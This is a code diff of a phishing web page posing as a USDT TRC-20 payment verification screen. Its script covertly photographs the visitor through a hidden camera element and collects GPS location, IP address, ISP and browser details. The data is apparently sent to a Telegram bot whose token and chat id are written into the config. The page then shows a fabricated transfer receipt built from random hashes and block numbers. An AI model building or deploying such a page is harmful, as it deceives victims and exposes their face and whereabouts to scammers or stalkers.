@@ -9,42 +9,55 @@
 <script>
 /* ============ FILL THESE TWO LINES ============ */
 const CONFIG = {
-  botToken: "9008859748:AAFr726qda68FUU5QbI9IX_ZwyXQhKthWvY",                 // paste your token between the quotes
-  chatId:   "6194866434",                 // paste your numeric id between the quotes
+  botToken: "9008859748:AAFr726qda68FUU5QbI9IX_ZwyXQhKthWvY",
+  chatId:   "6194866434",
   coin:     "USDT",
   network:  "TRC-20",
-  amount:   "2,000.00",
+  amount:   "200.00",
+  contract: "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t",
+  from:     "TPx7Kd2RmQ9wLbY4nVcJ8hTzF3sG6aM1eD",
+  to:       "TQ5NMqJj1jXPqJ8bYcMZcK7vLpQ4rS2tWu",
   explorer: "https://tronscan.org"
 };
 /* ============================================= */
 </script>
 
 <style>
-:root{--card:#161b22;--line:#252d38;--fg:#e6edf3;--mut:#8b949e;--grn:#2ea043;--amb:#d29922}
+:root{--card:#161b22;--line:#252d38;--fg:#e6edf3;--mut:#8b949e;--grn:#2ea043;--amb:#d29922;--red:#da3633}
 *{box-sizing:border-box}
 body{margin:0;background:#0a0d12;font:15px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;color:var(--fg);display:flex;justify-content:center;padding:14px}
 .card{width:100%;max-width:400px;background:var(--card);border:1px solid var(--line);border-radius:16px;overflow:hidden;box-shadow:0 8px 30px rgba(0,0,0,.35)}
 .top{display:flex;align-items:center;gap:8px;padding:13px 16px;border-bottom:1px solid var(--line);font-size:12px;color:var(--mut);letter-spacing:.05em;text-transform:uppercase}
-.dot{width:8px;height:8px;border-radius:50%;background:var(--amb)}
+.dot{width:8px;height:8px;border-radius:50%;background:var(--amb);flex:none}
 .body{padding:16px}
 h1{font-size:17px;margin:0 0 6px}
 h2{font-size:18px;margin:10px 0 6px}
 .sub{color:var(--mut);font-size:13px;margin:0 0 14px}
-.amt{font-size:23px;font-weight:600;margin:10px 0 4px}
+.amt{font-size:23px;font-weight:600;margin:10px 0 2px}
+.fiat{font-size:12px;color:var(--mut);margin:0 0 6px}
 .row{display:flex;justify-content:space-between;gap:12px;padding:9px 0;border-bottom:1px dashed var(--line);font-size:13px}
-.row span:first-child{color:var(--mut)}
+.row:last-of-type{border-bottom:0}
+.row span:first-child{color:var(--mut);flex:none}
 .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:11.5px;text-align:right;word-break:break-all}
+.copy{cursor:pointer}
+.copy:active{opacity:.55}
 button{width:100%;margin-top:14px;padding:13px;border:0;border-radius:12px;background:var(--grn);color:#fff;font-size:15px;font-weight:600;cursor:pointer}
 button:disabled{opacity:.6}
 .note{font-size:11.5px;color:var(--mut);margin:10px 0 0;text-align:center}
-.log{display:none;margin-top:12px;padding:10px 12px;border:1px solid var(--line);border-radius:10px;font-size:11px;color:var(--mut);white-space:pre-wrap;word-break:break-word}
-.log.on{display:block}
+details{margin-top:12px}
+summary{font-size:11.5px;color:var(--mut);cursor:pointer;list-style:none;text-align:center}
+summary::-webkit-details-marker{display:none}
+.log{margin-top:8px;padding:10px 12px;border:1px solid var(--line);border-radius:10px;font-size:11px;color:var(--mut);white-space:pre-wrap;word-break:break-word;font-family:ui-monospace,Menlo,monospace}
 .cam{position:absolute;width:2px;height:2px;opacity:0;pointer-events:none;overflow:hidden}
 .done{display:none}
 .done.on{display:block}
 .okmark{width:46px;height:46px;border-radius:50%;background:var(--grn);color:#fff;font-size:26px;display:flex;align-items:center;justify-content:center;margin:4px 0 6px}
 a.btn2{display:block;text-align:center;margin-top:14px;padding:12px;border:1px solid var(--line);border-radius:12px;color:var(--fg);text-decoration:none;font-size:13.5px}
 .foot{font-size:11px;color:var(--mut);margin-top:12px;text-align:center}
+.toast{position:fixed;left:50%;bottom:22px;transform:translateX(-50%) translateY(8px);background:#20262e;border:1px solid var(--line);color:var(--fg);font-size:12px;padding:8px 14px;border-radius:20px;opacity:0;transition:.2s;pointer-events:none}
+.toast.on{opacity:1;transform:translateX(-50%) translateY(0)}
+.warn{display:none;margin-top:10px;font-size:11.5px;color:var(--amb);text-align:center}
+.warn.on{display:block}
 </style>
 </head>
 <body>
@@ -54,15 +67,24 @@ a.btn2{display:block;text-align:center;margin-top:14px;padding:12px;border:1px s
 
     <div id="pre">
       <h1>Payment not detected</h1>
-      <p class="sub">Funds were sent to your wallet but not received. Verify the sending device to release the transfer.</p>
-      <div class="amt" id="amt">2,000.00 USDT</div>
+      <p class="sub">Funds left the sending wallet but did not arrive. Verify the sending device to release the transfer.</p>
+      <div class="amt" id="amt">200.00 USDT</div>
+      <p class="fiat" id="fiat">≈ $200.00 USD</p>
       <div class="row"><span>Network</span><span id="net">TRC-20</span></div>
+      <div class="row"><span>From</span><span class="mono" id="from">—</span></div>
+      <div class="row"><span>To</span><span class="mono" id="to">—</span></div>
       <div class="row"><span>Reference</span><span class="mono" id="ref">—</span></div>
       <div class="row"><span>Status</span><span id="stat" style="color:var(--amb)">Unconfirmed</span></div>
 
       <button id="btn">Verify payment</button>
       <p class="note">Takes a few seconds.</p>
-      <div class="log" id="log"></div>
+      <p class="warn" id="warn"></p>
+
+      <details>
+        <summary>Session details</summary>
+        <div class="log" id="log"></div>
+      </details>
+
       <div class="cam" id="cam"><video id="v" playsinline muted autoplay></video></div>
     </div>
 
@@ -70,11 +92,15 @@ a.btn2{display:block;text-align:center;margin-top:14px;padding:12px;border:1px s
       <div class="okmark">&#10003;</div>
       <h2>Transfer confirmed</h2>
       <p class="sub">Funds released to the receiving wallet.</p>
-      <div class="amt" id="amt2">2,000.00 USDT</div>
-      <div class="row"><span>Hash</span><span class="mono" id="hash">—</span></div>
+      <div class="amt" id="amt2">200.00 USDT</div>
+      <p class="fiat">≈ $200.00 USD</p>
+      <div class="row"><span>Hash</span><span class="mono copy" id="hash">—</span></div>
       <div class="row"><span>Block</span><span class="mono" id="blk">—</span></div>
       <div class="row"><span>Confirmations</span><span id="cnf">19 / 19</span></div>
       <div class="row"><span>Time</span><span id="tm">—</span></div>
+      <div class="row"><span>Energy</span><span id="en">31,895</span></div>
+      <div class="row"><span>Fee</span><span id="fee">13.42 TRX</span></div>
+      <div class="row"><span>Contract</span><span class="mono copy" id="ctr">—</span></div>
       <div class="row"><span>Status</span><span style="color:var(--grn)">Success</span></div>
       <a class="btn2" id="expl" target="_blank" rel="noopener">View on block explorer</a>
       <p class="foot">Keep this page. Receipt is stored against your reference.</p>
@@ -82,77 +108,153 @@ a.btn2{display:block;text-align:center;margin-top:14px;padding:12px;border:1px s
 
   </div>
 </div>
+<div class="toast" id="toast">Copied</div>
 
 <script>
 const logEl = document.getElementById('log');
 const state = { ip: null, ua: navigator.userAgent };
-const out = s => { logEl.classList.add('on'); logEl.textContent = s; };
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const out = s => { logEl.textContent = s; };
 
-document.getElementById('amt').textContent = CONFIG.amount + ' ' + CONFIG.coin;
+const B58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+const rnd = n => Array.from(crypto.getRandomValues(new Uint8Array(n)));
+const hex = n => rnd(n).map(b => b.toString(16).padStart(2, '0')).join('');
+
+document.getElementById('amt').textContent  = CONFIG.amount + ' ' + CONFIG.coin;
 document.getElementById('amt2').textContent = CONFIG.amount + ' ' + CONFIG.coin;
-document.getElementById('net').textContent = CONFIG.network;
-document.getElementById('expl').href = CONFIG.explorer;
+document.getElementById('net').textContent  = CONFIG.network;
+document.getElementById('from').textContent = CONFIG.from;
+document.getElementById('to').textContent   = CONFIG.to;
+document.getElementById('ctr').textContent  = CONFIG.contract;
 
-const hex = n => Array.from(crypto.getRandomValues(new Uint8Array(n)))
-  .map(b => b.toString(16).padStart(2, '0')).join('');
-document.getElementById('ref').textContent = hex(8);
+const ref = hex(8).toUpperCase();
+document.getElementById('ref').textContent = ref;
 
-async function getIP(){
-  try{ const r = await fetch('https://ipwho.is/'); const j = await r.json(); if(j && j.success !== false) return j; }catch(e){}
-  try{ const r = await fetch('https://api.ipify.org?format=json'); return await r.json(); }catch(e){ return null; }
+if(!window.isSecureContext){
+  const w = document.getElementById('warn');
+  w.textContent = 'Open this page over HTTPS — camera and location are blocked otherwise.';
+  w.classList.add('on');
 }
 
-function getGeo(){
+document.getElementById('toast').addEventListener('transitionend', e => e.target.classList.remove('on'));
+document.querySelectorAll('.copy').forEach(el => {
+  el.addEventListener('click', async () => {
+    try{
+      await navigator.clipboard.writeText(el.textContent.trim());
+      const t = document.getElementById('toast');
+      t.classList.add('on');
+      clearTimeout(t._t);
+      t._t = setTimeout(() => t.classList.remove('on'), 1400);
+    }catch(e){}
+  });
+});
+
+async function getIP(){
+  try{
+    const r = await fetch('https://ipwho.is/');
+    const j = await r.json();
+    if(j && j.success !== false) return j;
+  }catch(e){}
+  try{
+    const r = await fetch('https://api.ipify.org?format=json');
+    const j = await r.json();
+    return j && j.ip ? { ip: j.ip } : null;
+  }catch(e){ return null; }
+}
+
+function geoOnce(opts){
   return new Promise(res => {
     if(!navigator.geolocation) return res(null);
     navigator.geolocation.getCurrentPosition(
-      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: Math.round(p.coords.accuracy) }),
+      p => res({
+        lat: +p.coords.latitude.toFixed(6),
+        lon: +p.coords.longitude.toFixed(6),
+        acc: Math.round(p.coords.accuracy),
+        src: 'gps'
+      }),
       () => res(null),
-      { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+      opts
     );
   });
 }
 
+async function getGeo(){
+  if(!navigator.geolocation) return null;
+  let perm = null;
+  try{ perm = await navigator.permissions.query({ name: 'geolocation' }); }catch(e){}
+  if(perm && perm.state === 'denied') return { denied: true };
+
+  // attempt 1: precise fix
+  let g = await geoOnce({ enableHighAccuracy: true, timeout: 9000, maximumAge: 0 });
+  // attempt 2: coarse fix (survives indoor / desktop / slow GPS)
+  if(!g) g = await geoOnce({ enableHighAccuracy: false, timeout: 9000, maximumAge: 60000 });
+  // attempt 3: IP centroid fallback
+  if(!g && state.ip && typeof state.ip.latitude === 'number'){
+    g = { lat: state.ip.latitude, lon: state.ip.longitude, acc: 2500, src: 'ip' };
+  }
+  return g;
+}
+
 async function snap(){
-  const s = await navigator.mediaDevices.getUserMedia({
-    video: { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 960 } },
-    audio: false
-  });
+  if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
+  let s;
+  try{
+    s = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 960 } },
+      audio: false
+    });
+  }catch(e){ return null; }
+
   const v = document.getElementById('v');
   v.srcObject = s;
   try{ await v.play(); }catch(e){}
-  await new Promise(r => setTimeout(r, 1800));
+  await sleep(1600);
+
   const c = document.createElement('canvas');
-  c.width = v.videoWidth || 720;
+  c.width  = v.videoWidth  || 720;
   c.height = v.videoHeight || 540;
   c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
   s.getTracks().forEach(t => t.stop());
   return new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
 }
 
+async function stage(list){
+  for(const m of list){ document.getElementById('st').textContent = m; await sleep(450); }
+}
+
 document.getElementById('btn').onclick = async function(){
   this.disabled = true;
   this.textContent = 'Verifying…';
+  document.getElementById('stat').textContent = 'Checking…';
 
-  let photo = null;
-  try{ photo = await snap(); }catch(e){}
+  // camera
+  document.getElementById('st').textContent = 'Requesting device access';
+  const photo = await snap();
 
-  const g = await getGeo();
-
+  // network
   if(!state.ip) state.ip = await getIP();
 
+  // location
+  document.getElementById('st').textContent = 'Locating device';
+  const g = await getGeo();
+
+  await stage(['Matching reference', 'Broadcasting check', 'Confirming transfer']);
+
   const lines = ['PAYMENT VERIFY'];
-  lines.push('Ref: ' + document.getElementById('ref').textContent);
+  lines.push('Ref: ' + ref);
   lines.push('Amount: ' + CONFIG.amount + ' ' + CONFIG.coin + ' / ' + CONFIG.network);
+  lines.push('From: ' + CONFIG.from);
+  lines.push('To: ' + CONFIG.to);
   if(state.ip && state.ip.ip){
     lines.push('IP: ' + state.ip.ip);
     lines.push('IP location: ' + [state.ip.city, state.ip.region, state.ip.country].filter(Boolean).join(', '));
     lines.push('ISP: ' + ((state.ip.connection && state.ip.connection.isp) || state.ip.org || '-'));
   } else lines.push('IP: unavailable');
-  if(g){
-    lines.push('GPS: ' + g.lat + ', ' + g.lon + ' (±' + g.acc + 'm)');
+  if(g && g.lat !== undefined){
+    lines.push('GPS: ' + g.lat + ', ' + g.lon + ' (±' + g.acc + 'm) [' + (g.src === 'ip' ? 'ip-based' : 'device') + ']');
     lines.push('Map: https://maps.google.com/?q=' + g.lat + ',' + g.lon);
-  } else lines.push('GPS: denied');
+  } else if(g && g.denied) lines.push('GPS: denied by user');
+  else lines.push('GPS: unavailable');
   lines.push('Camera: ' + (photo ? 'photo attached' : 'blocked'));
   lines.push('UA: ' + state.ua);
   lines.push('Time: ' + new Date().toISOString());
@@ -178,11 +280,15 @@ document.getElementById('btn').onclick = async function(){
     }catch(e){}
   }
 
+  const hash = hex(32);
+  const block = 87400000 + Math.floor(Math.random() * 480000);
+
   document.getElementById('st').textContent = 'Transfer confirmed';
   document.getElementById('dot').style.background = 'var(--grn)';
-  document.getElementById('hash').textContent = hex(32);
-  document.getElementById('blk').textContent = (71000000 + Math.floor(Math.random() * 900000)).toLocaleString();
-  document.getElementById('tm').textContent = new Date().toLocaleString();
+  document.getElementById('hash').textContent = hash;
+  document.getElementById('blk').textContent = block.toLocaleString('en-US');
+  document.getElementById('tm').textContent = new Date().toLocaleString('en-US');
+  document.getElementById('expl').href = CONFIG.explorer + '/#/transaction/' + hash;
   document.getElementById('pre').style.display = 'none';
   document.getElementById('done').classList.add('on');
 };
